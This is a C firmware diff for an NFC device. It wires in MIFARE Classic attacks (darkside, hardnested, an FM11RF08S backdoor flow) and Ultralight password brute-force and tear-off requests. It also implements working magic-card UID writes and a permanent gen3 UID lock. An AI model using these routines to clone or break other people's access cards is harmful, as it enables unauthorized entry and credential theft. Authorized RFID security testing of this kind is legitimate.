     bool nested_rec = s_nested_recover_req; /* TL3/TL4 nested key recovery; consumed + cleared below */
     bool autopwn = s_autopwn_req;    /* TL18 autopwn (dict -> nested); consumed + cleared below */
+    bool darkside_rf = s_darkside_rf_req; /* TL16 darkside straight at the card; consumed + cleared below */
+    bool fm11 = s_fm11_req;          /* Fudan backdoor dump + static-nested; consumed + cleared below */
+    bool ul_pwd  = s_ul_pwd_req;     /* UL PWD_AUTH recovery; consumed in identify_and_read, cleared below */
+    bool ul_tear = s_ul_tear_req;    /* UL EEPROM tear-off;    consumed in identify_and_read, cleared below */
+    bool hardnested = s_hardnested_req; /* TL5 hardnested nonce collection; consumed + cleared below */
     if (nested_rec) { s_nested_state = (int)NOCSIF_NFC_NESTED_RUNNING; }
     if (autopwn)    { s_autopwn_state = (int)NOCSIF_NFC_AUTOPWN_RUNNING; }
+    if (ul_pwd)     { s_ul_pwd_state  = (int)NOCSIF_NFC_UL_RUNNING; }
+    if (ul_tear)    { s_ul_tear_state = (int)NOCSIF_NFC_UL_RUNNING; }
+    if (hardnested) { s_hardnested_state = (int)NOCSIF_NFC_HARDNESTED_RUNNING; }
 
     publish_status("scan");
     publish_readout(aat ? "NFC AAT sweep\xE2\x80\xA6" : capture ? "NFC reader capture\xE2\x80\xA6" :
                     autopwn ? "NFC autopwn\xE2\x80\xA6" :
+                    darkside_rf ? "NFC darkside\xE2\x80\xA6" :
+                    fm11 ? "NFC FM11RF08S backdoor flow\xE2\x80\xA6" :
+                    ul_pwd ? "NFC UL password\xE2\x80\xA6" :
+                    ul_tear ? "NFC UL tear-off\xE2\x80\xA6" :
+                    hardnested ? "NFC hardnested collect\xE2\x80\xA6" :
                     nested_rec ? "NFC nested recovery\xE2\x80\xA6" :
                     nested ? "NFC nested probe\xE2\x80\xA6" :
                     selftest ? "NFC self-test\xE2\x80\xA6" : "Scanning\xE2\x80\xA6");
@@ -3606,31 +5210,78 @@ static void do_read(void)
             if (selftest && found) {
                 s_test_result = NOCSIF_NFC_TEST_OK;
             }
-            if (!found && !selftest && !nested && !nested_rec && !autopwn) {
+            if (!found && !selftest && !nested && !nested_rec && !autopwn && !darkside_rf && !fm11 && !ul_pwd && !ul_tear && !hardnested) {
                 publish_status("none");
                 publish_readout("No tag in field. Hold a tag to the front and tap again.");
+            }
+            /* UL attacks only run inside the Type-2 branch; if that branch never executed (no tag, or
+             * a non-Type-2 tag), the state is still RUNNING — finish it here with a plain verdict. */
+            if (ul_pwd && s_ul_pwd_state == (int)NOCSIF_NFC_UL_RUNNING) {
+                s_ul_pwd_state = (int)NOCSIF_NFC_UL_NOCARD;
+                snprintf(s_ul_pwd.msg, sizeof s_ul_pwd.msg, "%s",
+                         found ? "Tag in field is not a UL / NTAG (Type-2) tag."
+                               : "No UL / NTAG tag in field — hold one to the front.");
+                publish_status("none");
+                publish_readout(s_ul_pwd.msg);
+            }
+            if (ul_tear && s_ul_tear_state == (int)NOCSIF_NFC_UL_RUNNING) {
+                s_ul_tear_state = (int)NOCSIF_NFC_UL_NOCARD;
+                snprintf(s_ul_tear.msg, sizeof s_ul_tear.msg, "%s",
+                         found ? "Tag in field is not a UL / NTAG (Type-2) tag."
+                               : "No UL / NTAG tag in field — hold one to the front.");
+                publish_status("none");
+                publish_readout(s_ul_tear.msg);
+            }
+            if (!found && fm11) {
+                publish_status("none");
+                snprintf(s_fm11_res.verdict, sizeof s_fm11_res.verdict,
+                         "No MIFARE Classic in field — hold one to the front.");
+                publish_readout(s_fm11_res.verdict);
             }
             if (!found && nested) {
                 publish_status("none");
                 publish_readout("Nested probe: no MIFARE Classic in field.");
             }
-            if (!found && nested_rec) {
+            /* nested armed but classic_nested_recover never engaged a Classic (no card, or a non-Classic
+             * tag) -> state still RUNNING. Flag no_card + mark NOCARD so the op screen's wait loop keeps
+             * searching and re-arms until a Classic lands (mirrors autopwn). A Classic that engaged but
+             * lacked an anchor key marks NOCARD from inside the run with no_card=false, so it won't loop. */
+            if (nested_rec && s_nested_state == (int)NOCSIF_NFC_NESTED_RUNNING) {
                 publish_status("none");
+                s_nested.no_card       = true;
+                s_nested.sectors_total = 0;   /* nothing engaged -> the op screen shows "Searching", not progress */
                 nested_finish("No MIFARE Classic in field — hold one to the front.",
                               (int)NOCSIF_NFC_NESTED_NOCARD);
             }
-            if (!found && autopwn) {
+            /* autopwn armed but classic_autopwn never ran (no card, or a non-Classic tag) -> the state is
+             * still RUNNING. Mark NOCARD (like the UL paths above) so the op screen's wait loop knows to
+             * keep searching and re-arm until a Classic actually lands. */
+            if (autopwn && s_autopwn_state == (int)NOCSIF_NFC_AUTOPWN_RUNNING) {
                 publish_status("none");
                 snprintf(s_autopwn.verdict, sizeof s_autopwn.verdict,
                          "No MIFARE Classic in field — hold one to the front.");
                 s_autopwn_state = (int)NOCSIF_NFC_AUTOPWN_NOCARD;
                 publish_readout(s_autopwn.verdict);
             }
+            if (!found && darkside_rf) {
+                publish_status("none");
+                publish_readout("Darkside: no MIFARE Classic in field — hold one to the front.");
+            }
+            if (!found && hardnested) {
+                publish_status("none");
+                s_hardnested_state = (int)NOCSIF_NFC_HARDNESTED_NOCARD;
+                publish_readout("Hardnested: no MIFARE Classic in field — hold one to the front.");
+            }
         }
     }
     s_nested_req = false;            /* one-shot, whether or not a tag was present */
     s_nested_recover_req = false;    /* one-shot (see classic_nested_recover)       */
     s_autopwn_req = false;           /* one-shot (see classic_autopwn)              */
+    s_darkside_rf_req = false;       /* one-shot (see classic_darkside_run)         */
+    s_fm11_req = false;              /* one-shot (see classic_fm11_run)              */
+    s_ul_pwd_req = false;            /* one-shot (consumed by ul_pwd_run)           */
+    s_ul_tear_req = false;           /* one-shot (consumed by ul_tear_run)          */
+    s_hardnested_req = false;        /* one-shot (see classic_hardnested_collect)   */
 
     nocsif_sdcard_unlock();
 
@@ -4198,11 +5849,24 @@ static void do_ndef(void)
  *
  * Magic tags are blank reprogrammable cards whose normally read-only manufacturer block (block 0)
  * can be rewritten, letting a read or saved dump be copied onto them (authorized testing of the
- * operator's own credentials). This increment drives the two classes the ST25R3916 can open on its
- * own: gen1a (a backdoor wake unlocks un-authenticated block R/W) and gen2 (block 0 is writable
- * after an ordinary CRYPTO1 auth). gen3 / gen4 / Supercard are detected + reported only — their
- * config command sets are left to the desktop tools. Everything runs on the NFC worker under the SD
- * lock, like do_read / do_write; the write ops reuse the write-engine result (s_wr / s_wr_state).
+ * operator's own credentials). Classes driven here, each by its own public command set:
+ *   - gen1a   : a backdoor wake (0x40/0x43) unlocks un-authenticated block R/W.
+ *   - gen2    : block 0 is writable after an ordinary CRYPTO1 sector-0 auth.
+ *   - gen3    : a plain NFC-A "APDU" (90F0CCCC10 + 16B) rewrites block 0 directly, no backdoor
+ *               wake — plus an optional, caller-only, irreversible UID lock (90FD111100).
+ *   - gen4 GDM: a CRYPTO1 "magic auth" (command 0x80 / block 0x00, key 000000000000, in place of
+ *               the normal 0x60/0x61 <sector>) opens the same backdoor a sector auth would, then
+ *               the ordinary encrypted WRITE/READ drive block 0 (and, sector by sector, the rest of
+ *               the card). The class's own extended config/hidden-block commands (0xE0/0xE1 read/
+ *               write config, 0x38/0xA8 read/write hidden block) need a raw encrypted-command
+ *               primitive the shared RfalMf1Class engine doesn't expose (readBlock/writeBlock hard-
+ *               code 0x30/0xA0) — out of scope here, left to the desktop tools like gen4 GTU.
+ *   - super   : (the password-less "Gen2" Super variant) a 5-command raw knock (30 F3/2A/BD/EF/01),
+ *               then the new UID sent one byte per "30 <byte>" command (always 7, zero-padded for a
+ *               4-byte UID), then a HLTA (50 00) that — unlike a compliant tag — answers and commits
+ *               the write. One-time: there is no unlock/relock pair to drive, just this single pass.
+ * Everything runs on the NFC worker under the SD lock, like do_read / do_write; the write ops reuse
+ * the write-engine result (s_wr / s_wr_state).
  * ==================================================================================== */
 
 /* A factory-blank MIFARE Classic image, used by the Wipe/revert op (WR11). Block 0 is a well-formed
@@ -4337,20 +6001,20 @@ static void magic_describe(nocsif_nfc_magic_t *m)
         m->uid_writable = true;  break;
     case NOCSIF_NFC_MAGIC_GEN3:
         snprintf(m->name, sizeof m->name, "gen3");
-        snprintf(m->detail, sizeof m->detail, "Manufacturer-command UID write \xC2\xB7 desktop tool");
-        m->uid_writable = false; break;
+        snprintf(m->detail, sizeof m->detail, "APDU UID write \xC2\xB7 block 0 writable (no key)");
+        m->uid_writable = true;  break;
     case NOCSIF_NFC_MAGIC_GEN4_GTU:
         snprintf(m->name, sizeof m->name, "gen4 GTU");
         snprintf(m->detail, sizeof m->detail, "gen4 GTU shadow \xC2\xB7 config via desktop tool");
         m->uid_writable = false; break;
     case NOCSIF_NFC_MAGIC_GEN4_GDM:
         snprintf(m->name, sizeof m->name, "gen4 GDM");
-        snprintf(m->detail, sizeof m->detail, "gen4 GDM magic-auth \xC2\xB7 config via desktop tool");
-        m->uid_writable = false; break;
+        snprintf(m->detail, sizeof m->detail, "gen4 GDM magic-auth \xC2\xB7 block 0 writable");
+        m->uid_writable = true;  break;
     case NOCSIF_NFC_MAGIC_SUPER:
         snprintf(m->name, sizeof m->name, "super");
-        snprintf(m->detail, sizeof m->detail, "Supercard (APDU) \xC2\xB7 config via desktop tool");
-        m->uid_writable = false; break;
+        snprintf(m->detail, sizeof m->detail, "Super UID \xC2\xB7 one-time write (no key)");
+        m->uid_writable = true;  break;
     case NOCSIF_NFC_MAGIC_UNKNOWN:
         snprintf(m->name, sizeof m->name, "magic?");
         snprintf(m->detail, sizeof m->detail, "Answered a magic probe \xC2\xB7 class unclear");
@@ -4468,6 +6132,213 @@ static bool magic_block_for(uint16_t b, uint8_t out[16])
     }
 }
 
+/* ---- gen3 (APDU) write + optional lock --------------------------------------------------------
+ * No backdoor wake: these two commands ride a perfectly ordinary NFC-A activation (same discovery/
+ * select the gen2 path already does), so they just need the high-level exchange (nfc_xchg adds CRC,
+ * same helper gen4_gtu_hello above uses). The public notes don't give a status word to check, so
+ * success here just means the card answered inside the frame-wait time. */
+static bool gen3_write_block0(const uint8_t data[16])
+{
+    uint8_t tx[5 + 16] = { 0x90, 0xF0, 0xCC, 0xCC, 0x10 };
+    memcpy(tx + 5, data, 16);
+    uint8_t rx[16]; uint16_t rb = 0;
+    ReturnCode e = nfc_xchg(tx, sizeof tx, rx, sizeof rx, &rb, RFAL_FWT_NONE);
+    ESP_LOGW(TAG, "  gen3 WRITE block0 -> %d (rx %u B: %02X %02X)", (int)e, rb,
+             rb > 0 ? rx[0] : 0, rb > 1 ? rx[1] : 0);
+    return e == ERR_NONE;
+}
+
+/* Permanently freeze the UID (irreversible — never called except by a dedicated, caller-only
+ * request; see nocsif_nfc_request_magic_gen3_lock). */
+static bool gen3_lock(void)
+{
+    uint8_t tx[5] = { 0x90, 0xFD, 0x11, 0x11, 0x00 };
+    uint8_t rx[16]; uint16_t rb = 0;
+    ReturnCode e = nfc_xchg(tx, sizeof tx, rx, sizeof rx, &rb, RFAL_FWT_NONE);
+    ESP_LOGW(TAG, "  gen3 LOCK -> %d (rx %u B: %02X %02X)", (int)e, rb,
+             rb > 0 ? rx[0] : 0, rb > 1 ? rx[1] : 0);
+    return e == ERR_NONE;
+}
+
+/* Drive a gen3 (APDU) target: the backdoor command only ever rewrites block 0 (UID + BCC/SAK/ATQA
+ * together) — there is no "write block N" variant — so this writes block 0 and ignores `count`
+ * beyond it. Assumes the device is already activated (discovery done by the caller, like gen2). */
+static void magic_write_gen3(uint16_t count)
+{
+    (void)count;
+    uint8_t data[16];
+    if (!magic_block_for(0, data)) {
+        snprintf(s_wr.message, sizeof s_wr.message, "Nothing staged for a gen3 UID write.");
+        s_wr_state = (int)NOCSIF_NFC_WR_ERROR;
+        return;
+    }
+    s_wr.requested = 1;
+    if (!gen3_write_block0(data)) {
+        s_wr.fail_block = 0;
+        write_finish();
+        return;
+    }
+    s_wr.written = 1;
+    if (s_magic_verify) {
+        vTaskDelay(pdMS_TO_TICKS(5));
+        uint8_t tx[2] = { 0x30, 0x00 };
+        uint8_t rx[16]; uint16_t rb = 0;
+        if (nfc_xchg(tx, sizeof tx, rx, sizeof rx, &rb, RFAL_FWT_NONE) == ERR_NONE && rb >= 4 &&
+            memcmp(rx, data, 4) == 0) {
+            s_wr.verified = 1;
+        } else if (s_wr.fail_block < 0) {
+            s_wr.fail_block = 0;
+        }
+    }
+    write_finish();
+}
+
+/* ---- gen4 GDM write (magic-auth backdoor) ------------------------------------------------------
+ * GDM's backdoor is a CRYPTO1 "magic auth": the same 3-pass handshake as a normal sector auth, but
+ * issued as command 0x80 / block 0x00 (not 0x60/0x61 <sector>), keyed with six zero bytes (the
+ * published GDM default — see RfalMf1Class::authenticate's generic authCmd parameter). Once that
+ * session is live the backdoor accepts the ordinary encrypted WRITE/READ (0xA0/0x30) against block 0
+ * — and, re-authenticated sector by sector exactly like magic_write_gen2, the rest of the card. */
+static const uint8_t GDM_MAGIC_KEY[RFAL_MF1_KEY_LEN] = { 0x00, 0x00, 0x00, 0x00, 0x00, 0x00 };
+#define GDM_MAGIC_AUTH_CMD  0x80U
+
+static void magic_write_gen4_gdm(const rfalNfcDevice *dev, uint16_t count)
+{
+    if (s_mf1 == NULL || dev->nfcid == NULL || dev->nfcidLen < 4U) {
+        snprintf(s_wr.message, sizeof s_wr.message, "gen4 GDM write needs a 4-byte-UID Classic in field.");
+        s_wr_state = (int)NOCSIF_NFC_WR_ERROR;
+        return;
+    }
+    rfalNfcDevice authDev = *dev;
+    authDev.nfcid    = dev->nfcid + (dev->nfcidLen - 4U);
+    authDev.nfcidLen = 4U;
+    s_nfc->rfalNfcaPollerInitialize();
+
+    uint8_t numSectors = (count > 64U) ? 40U : 16U;
+    int req = 0, written = 0, verified = 0;
+    for (uint8_t sec = 0; sec < numSectors; sec++) {
+        int16_t first = RfalMf1Class::sectorFirstBlock(sec);
+        uint8_t cnt   = RfalMf1Class::sectorBlockCount(sec);
+        if (first < 0 || cnt == 0) { continue; }
+
+        uint8_t staged[16][16]; bool want[16] = { false }; bool any = false;
+        for (uint8_t b = 0; b < cnt && b < 16U; b++) {
+            uint16_t blk = (uint16_t)(first + b);
+            if (blk >= count) { break; }
+            if (magic_block_for(blk, staged[b])) { want[b] = true; any = true; }
+        }
+        if (!any) { continue; }
+
+        if (!nfca_fresh_select(dev)) { continue; }
+        rfalMf1CryptoState st;
+        if (s_mf1->authenticate(&st, &authDev, 0x00, GDM_MAGIC_KEY, (uint8_t)GDM_MAGIC_AUTH_CMD) != ERR_NONE) {
+            for (uint8_t b = 0; b < cnt && b < 16U; b++) if (want[b]) { req++; if (s_wr.fail_block < 0) s_wr.fail_block = (int8_t)first; }
+            continue;
+        }
+
+        for (uint8_t b = 0; b < cnt && b < 16U; b++) {
+            if (!want[b]) { continue; }
+            uint16_t blk = (uint16_t)(first + b);
+            req++;
+            if (s_mf1->writeBlock(&st, (uint8_t)blk, staged[b]) != ERR_NONE) {
+                if (s_wr.fail_block < 0) { s_wr.fail_block = (int8_t)(blk > 127 ? 127 : blk); }
+                continue;
+            }
+            written++;
+            if (s_magic_verify) {
+                uint8_t rb16[16];
+                if (s_mf1->readBlock(&st, (uint8_t)blk, rb16) == ERR_NONE && memcmp(rb16, staged[b], 16) == 0) { verified++; }
+                else if (s_wr.fail_block < 0) { s_wr.fail_block = (int8_t)(blk > 127 ? 127 : blk); }
+            }
+        }
+    }
+    s_reader->rfalFieldOff();
+    s_wr.requested = req;
+    s_wr.written   = written;
+    s_wr.verified  = verified;
+    write_finish();
+}
+
+/* ---- Super UID one-time write (password-less "Gen2" variant) ----------------------------------
+ * Raw ISO14443-3A frames (CRC added by nfc_xchg, same as the gen3 path) after a normal activation:
+ * a 5-command knock, then the new UID one byte per "30 <byte>" command (always 7, zero-padded for a
+ * 4-byte UID), then a HLTA that — unlike a compliant tag's silent halt — answers and commits the
+ * write. No separate unlock/relock: the knock IS the unlock, and the HLTA IS the relock/commit. */
+static bool super_cmd(uint8_t a, uint8_t b, uint8_t *status)
+{
+    uint8_t tx[2] = { a, b };
+    uint8_t rx[18]; uint16_t rb = 0;
+    if (nfc_xchg(tx, sizeof tx, rx, sizeof rx, &rb, RFAL_FWT_NONE) != ERR_NONE || rb < 1) { return false; }
+    if (status != NULL) { *status = rx[0]; }
+    return true;
+}
+
+static void magic_write_super(uint16_t count)
+{
+    (void)count;
+    uint8_t data[16];
+    if (!magic_block_for(0, data)) {
+        snprintf(s_wr.message, sizeof s_wr.message, "Nothing staged for a Super UID write.");
+        s_wr_state = (int)NOCSIF_NFC_WR_ERROR;
+        return;
+    }
+    s_wr.requested = 1;
+
+    static const uint8_t knock[5] = { 0xF3, 0x2A, 0xBD, 0xEF, 0x01 };
+    uint8_t status = 0;
+    bool ok = true;
+    for (int i = 0; i < 5 && ok; i++) { ok = super_cmd(0x30, knock[i], &status); }
+    for (int i = 0; i < 7 && ok; i++) { ok = super_cmd(0x30, (i < 4) ? data[i] : 0x00, &status); }
+    if (ok) { ok = super_cmd(0x50, 0x00, &status); }   /* HLTA — commits the write (doc: answers 0x22) */
+    ESP_LOGW(TAG, "  Super UID write %s (last status 0x%02X)", ok ? "sequence done" : "aborted mid-sequence", status);
+
+    if (!ok) {
+        /* Failed before any write committed (the knock itself, or an early UID byte) — report this
+         * directly rather than through write_finish(), which would overwrite it with its generic
+         * written-count message (same reasoning as gen1a's "not a gen1a tag?" bypass above). */
+        snprintf(s_wr.message, sizeof s_wr.message, "Super UID write: no answer mid-sequence (status 0x%02X) — card may not be this class.", status);
+        s_wr_state = (int)NOCSIF_NFC_WR_ERROR;
+        return;
+    }
+    s_wr.written = 1;
+
+    if (s_magic_verify) {
+        /* Doc's own note: the card goes briefly silent after the commit, then answers WUPA with the
+         * NEW uid — give it the settle time and more than one activation attempt. Deactivate first:
+         * the field is still live from the write sequence above and RFAL still thinks it's selected. */
+        s_nfc->rfalNfcDeactivate(false);
+        for (int i = 0; i < 6; i++) { s_nfc->rfalNfcWorker(); vTaskDelay(pdMS_TO_TICKS(1)); }
+        bool matched = false;
+        for (int attempt = 0; attempt < 4 && !matched; attempt++) {
+            vTaskDelay(pdMS_TO_TICKS(60));
+            rfalNfcDiscoverParam disc;
+            memset(&disc, 0, sizeof disc);
+            disc.compMode      = RFAL_COMPLIANCE_MODE_NFC;
+            disc.techs2Find    = RFAL_NFC_POLL_TECH_A;
+            disc.totalDuration = 150;
+            disc.devLimit      = 1;
+            if (s_nfc->rfalNfcDiscover(&disc) != ERR_NONE) { continue; }
+            uint32_t deadline = xTaskGetTickCount() + pdMS_TO_TICKS(350U);
+            while ((int32_t)(xTaskGetTickCount() - deadline) < 0) {
+                s_nfc->rfalNfcWorker();
+                if ((int)s_nfc->rfalNfcGetState() == (int)RFAL_NFC_STATE_ACTIVATED) {
+                    rfalNfcDevice *nd = NULL;
+                    if (s_nfc->rfalNfcGetActiveDevice(&nd) == ERR_NONE && nd != NULL &&
+                        nd->nfcid != NULL && nd->nfcidLen >= 4U && memcmp(nd->nfcid, data, 4) == 0) {
+                        matched = true;
+                    }
+                    break;
+                }
+                vTaskDelay(pdMS_TO_TICKS(2));
+            }
+            s_nfc->rfalNfcDeactivate(false);
+            for (int i = 0; i < 6; i++) { s_nfc->rfalNfcWorker(); vTaskDelay(pdMS_TO_TICKS(1)); }
+        }
+        if (matched) { s_wr.verified = 1; } else if (s_wr.fail_block < 0) { s_wr.fail_block = 0; }
+    }
+    write_finish();
+}
+
 /* Drive a gen1a target: re-open the backdoor before each block (the most compatible path — some
  * gen1a chips drop the magic state after a write), then write the staged bytes with an optional
  * read-back verify in the same session. Fills s_wr (written / verified / fail_block). */
@@ -4541,8 +6412,8 @@ static void magic_write_gen2(const rfalNfcDevice *dev, uint16_t count)
 
         uint8_t key[RFAL_MF1_KEY_LEN];
         uint8_t cmd = RFAL_MF1_AUTH_KEY_A;
-        bool haveKey = classic_find_key(dev, &authDev, (uint8_t)first, RFAL_MF1_AUTH_KEY_A, NULL, 0, key);
-        if (!haveKey) { haveKey = classic_find_key(dev, &authDev, (uint8_t)first, RFAL_MF1_AUTH_KEY_B, NULL, 0, key); cmd = RFAL_MF1_AUTH_KEY_B; }
+        bool haveKey = classic_find_key(dev, &authDev, (uint8_t)first, RFAL_MF1_AUTH_KEY_A, NULL, 0, key, false);
+        if (!haveKey) { haveKey = classic_find_key(dev, &authDev, (uint8_t)first, RFAL_MF1_AUTH_KEY_B, NULL, 0, key, false); cmd = RFAL_MF1_AUTH_KEY_B; }
         if (!haveKey) {                                      /* locked sector — count its wanted blocks as failed */
             for (uint8_t b = 0; b < cnt && b < 16U; b++) if (want[b]) { req++; if (s_wr.fail_block < 0) s_wr.fail_block = (int8_t)first; }
             continue;
@@ -4575,8 +6446,9 @@ static void magic_write_gen2(const rfalNfcDevice *dev, uint16_t count)
 }
 
 /* Consume one staged magic write/clone/wipe request (nocsif_nfc_magic_write -> s_magic_write_req).
- * Discovers the target, resolves its class (forced from a probe, else auto), and routes to the gen1a
- * backdoor or gen2 auth+write path. Runs on the worker under the SD lock; fills the write result. */
+ * Discovers the target, resolves its class (forced from a probe, else auto), and routes to the
+ * gen1a backdoor, or (after a normal activation) the gen2/gen3/gen4-GDM/Super write path matching
+ * `cls`. Runs on the worker under the SD lock; fills the write result. */
 static void do_magic(void)
 {
     s_magic_write_req = false;
@@ -4609,7 +6481,8 @@ static void do_magic(void)
         return;
     }
 
-    /* Otherwise discover + activate an NFC-A Classic and drive it as a gen2 (auth + block write). */
+    /* Otherwise discover + activate an NFC-A Classic and drive it per `cls` (gen2 auth+write is the
+     * default for NONE/UNKNOWN/GEN4_GTU, since those have no write path of their own here). */
     rfalNfcDiscoverParam disc;
     memset(&disc, 0, sizeof disc);
     disc.compMode      = RFAL_COMPLIANCE_MODE_NFC;
@@ -4631,7 +6504,12 @@ static void do_magic(void)
                     } else {
                         uint16_t count = s_magic_n ? s_magic_n : 64U;
                         if ((nocsif_nfc_magic_op_t)s_magic_op == NOCSIF_NFC_MAGIC_OP_UID) { count = 1; }
-                        magic_write_gen2(dev, count);
+                        switch (cls) {
+                        case NOCSIF_NFC_MAGIC_GEN3:      magic_write_gen3(count);          break;
+                        case NOCSIF_NFC_MAGIC_GEN4_GDM:  magic_write_gen4_gdm(dev, count);  break;
+                        case NOCSIF_NFC_MAGIC_SUPER:     magic_write_super(count);          break;
+                        default:                         magic_write_gen2(dev, count);      break;
+                        }
                     }
                     handled = true;
                 }
@@ -4645,6 +6523,73 @@ static void do_magic(void)
 
     if (!handled && s_wr_state == (int)NOCSIF_NFC_WR_BUSY) {
         snprintf(s_wr.message, sizeof s_wr.message, "No magic tag in field. Hold it still and retry.");
+        s_wr_state = (int)NOCSIF_NFC_WR_ERROR;
+        publish_status("none");
+    }
+    nocsif_sdcard_unlock();
+}
+
+/* Consume a staged gen3 permanent-lock request (nocsif_nfc_request_magic_gen3_lock ->
+ * s_magic_gen3_lock_req). Deliberately its OWN request, separate from do_magic()'s write/clone/wipe
+ * pipeline, so this irreversible command only ever fires when a caller asks for it by name — never
+ * as a side effect of a UID write. Runs on the worker under the SD lock; fills the write result. */
+static void do_magic_gen3_lock(void)
+{
+    s_magic_gen3_lock_req = false;
+    /* s_wr was pre-seeded BUSY by the launcher. */
+
+    if (!nocsif_sdcard_lock(1500)) {
+        snprintf(s_wr.message, sizeof s_wr.message, "SPI bus busy — try again.");
+        s_wr_state = (int)NOCSIF_NFC_WR_ERROR;
+        publish_status("busy");
+        return;
+    }
+    if (!s_brought_up) { bring_up(); }
+    if (!s_brought_up) {
+        snprintf(s_wr.message, sizeof s_wr.message, "NFC bring-up failed.");
+        s_wr_state = (int)NOCSIF_NFC_WR_ERROR;
+        nocsif_sdcard_unlock();
+        return;
+    }
+
+    publish_status("write");
+    publish_readout("Locking gen3 UID \xE2\x80\x94 this is permanent. Hold the tag still.");
+
+    rfalNfcDiscoverParam disc;
+    memset(&disc, 0, sizeof disc);
+    disc.compMode      = RFAL_COMPLIANCE_MODE_NFC;
+    disc.techs2Find    = RFAL_NFC_POLL_TECH_A;
+    disc.totalDuration = NFC_DISCOVER_MS;
+    disc.devLimit      = 1;
+    bool handled = false;
+    if (s_nfc->rfalNfcDiscover(&disc) == ERR_NONE) {
+        uint32_t deadline = xTaskGetTickCount() + pdMS_TO_TICKS((uint32_t)NFC_DISCOVER_MS + 200U);
+        while ((int32_t)(xTaskGetTickCount() - deadline) < 0) {
+            s_nfc->rfalNfcWorker();
+            if ((int)s_nfc->rfalNfcGetState() == (int)RFAL_NFC_STATE_ACTIVATED) {
+                rfalNfcDevice *dev = NULL;
+                if (s_nfc->rfalNfcGetActiveDevice(&dev) == ERR_NONE && dev != NULL) {
+                    bool ok = gen3_lock();
+                    s_wr.requested = 1;
+                    s_wr.written   = ok ? 1 : 0;
+                    snprintf(s_wr.message, sizeof s_wr.message, ok
+                             ? "gen3 UID permanently locked."
+                             : "gen3 lock command got no answer — not a gen3 tag?");
+                    s_wr_state = (int)(ok ? NOCSIF_NFC_WR_DONE : NOCSIF_NFC_WR_ERROR);
+                    publish_status(ok ? "ok" : "wr?");
+                    publish_readout(s_wr.message);
+                    handled = true;
+                }
+                break;
+            }
+            vTaskDelay(pdMS_TO_TICKS(2));
+        }
+    }
+    s_nfc->rfalNfcDeactivate(false);
+    for (int i = 0; i < 8; i++) { s_nfc->rfalNfcWorker(); vTaskDelay(pdMS_TO_TICKS(1)); }
+
+    if (!handled) {
+        snprintf(s_wr.message, sizeof s_wr.message, "No tag in field. Hold it still and retry.");
         s_wr_state = (int)NOCSIF_NFC_WR_ERROR;
         publish_status("none");
     }
@@ -4673,6 +6618,7 @@ static void scan_loop(void)
     set_scan_state(NOCSIF_NFC_SCAN_WAITING);
     publish_status("tap");
     publish_readout("Place a tag against the front of the watch\xE2\x80\xA6");
+    s_card_present = -1;                 /* unknown until the first failed cycle's presence probe runs */
 
     while (s_scan_on) {
         bool found = false;
@@ -6368,6 +8314,7 @@ static void nfc_task(void *arg)
         else if (s_emu_on)         { emu_loop(); }        /* card emulation / listen mode (emulate_start)      */
         else if (s_magic_write_req){ do_magic(); }        /* WR9-WR11 magic UID write / clone / wipe          */
         else if (s_magic_probe_req){ do_magic_probe(); }  /* RD23 magic-class probe (nocsif_nfc_request_magic_probe) */
+        else if (s_magic_gen3_lock_req) { do_magic_gen3_lock(); } /* gen3 permanent UID lock (caller-only)     */
         else if (s_write_req)      { do_write(); }        /* staged tag write (nocsif_nfc_write_blocks)       */
         else if (s_ndef_req)       { do_ndef(); }         /* staged NDEF compose-write (nocsif_nfc_ndef_write) */
         else                       { do_read(); }         /* one-shot read / self-test (request_read/selftest) */
@@ -6591,6 +8538,13 @@ void nocsif_nfc_request_nested_selftest(void)
     xTaskNotifyGive(s_task);
 }
 
+void nocsif_nfc_request_darkside_selftest(void)
+{
+    if (s_task == NULL) { return; }         /* safe mode: no worker */
+    s_darkside_selftest_req = true;         /* consumed by the next do_read() — pure compute, runs off the bridge task */
+    xTaskNotifyGive(s_task);
+}
+
 void nocsif_nfc_request_autopwn(void)
 {
     if (s_task == NULL) {                   /* safe mode: no worker */
@@ -6599,6 +8553,79 @@ void nocsif_nfc_request_autopwn(void)
     }
     s_autopwn_state = (int)NOCSIF_NFC_AUTOPWN_RUNNING;   /* UI shows "running" before the worker picks up */
     s_autopwn_req   = true;                 /* consumed by the next do_read() (see classic_autopwn) */
+    xTaskNotifyGive(s_task);
+}
+
+void nocsif_nfc_request_darkside(void)
+{
+    if (s_task == NULL) { return; }         /* safe mode: no worker */
+    s_darkside_rf_req = true;               /* consumed by the next do_read() (see classic_darkside_run) */
+    xTaskNotifyGive(s_task);
+}
+
+void nocsif_nfc_request_fm11(void)
+{
+    if (s_task == NULL) { return; }         /* safe mode: no worker */
+    s_fm11_req = true;                      /* consumed by the next do_read() (see classic_fm11_run) */
+    xTaskNotifyGive(s_task);
+}
+
+const nocsif_fm11_result_t *nocsif_nfc_last_fm11(void) { return &s_fm11_res; }
+
+/* ---- UL attack API (MIFARE Ultralight / NTAG21x) ----------------------------------
+ * Stage the attack parameters + wake the worker; the request is consumed by the next do_read() and
+ * routed to nfc_ul from identify_and_read's Type-2 branch. Non-blocking / LVGL-callback-safe. */
+void nocsif_nfc_request_ul_pwd(bool brute, uint32_t brute_start, uint32_t brute_count)
+{
+    if (s_task == NULL) { s_ul_pwd_state = (int)NOCSIF_NFC_UL_NOCARD; return; }   /* safe mode: no worker */
+    s_ul_pwd_brute   = brute;
+    s_ul_brute_start = brute_start;
+    s_ul_brute_count = (brute_count == 0u || brute_count > NOCSIF_UL_BRUTE_MAX)
+                         ? NOCSIF_UL_BRUTE_MAX : brute_count;
+    s_ul_cancel      = false;
+    s_ul_pwd_state   = (int)NOCSIF_NFC_UL_RUNNING;   /* UI shows "running" before the worker picks up */
+    s_ul_pwd_req     = true;
+    xTaskNotifyGive(s_task);
+}
+
+void nocsif_nfc_request_ul_tearoff(uint8_t page, const uint8_t data[4], uint32_t tear_us, uint32_t cycles)
+{
+    if (s_task == NULL) { s_ul_tear_state = (int)NOCSIF_NFC_UL_NOCARD; return; }  /* safe mode: no worker */
+    s_ul_tear_page = page;
+    if (data != NULL) { memcpy(s_ul_tear_data, data, 4); } else { memset(s_ul_tear_data, 0, 4); }
+    s_ul_tear_us     = (tear_us > 5000u) ? 5000u : tear_us;  /* clamp the busy-wait (us) to a sane ceiling */
+    s_ul_tear_cycles = (cycles == 0u) ? 1u : (cycles > 64u ? 64u : cycles);
+    s_ul_cancel      = false;
+    s_ul_tear_state  = (int)NOCSIF_NFC_UL_RUNNING;
+    s_ul_tear_req    = true;
+    xTaskNotifyGive(s_task);
+}
+
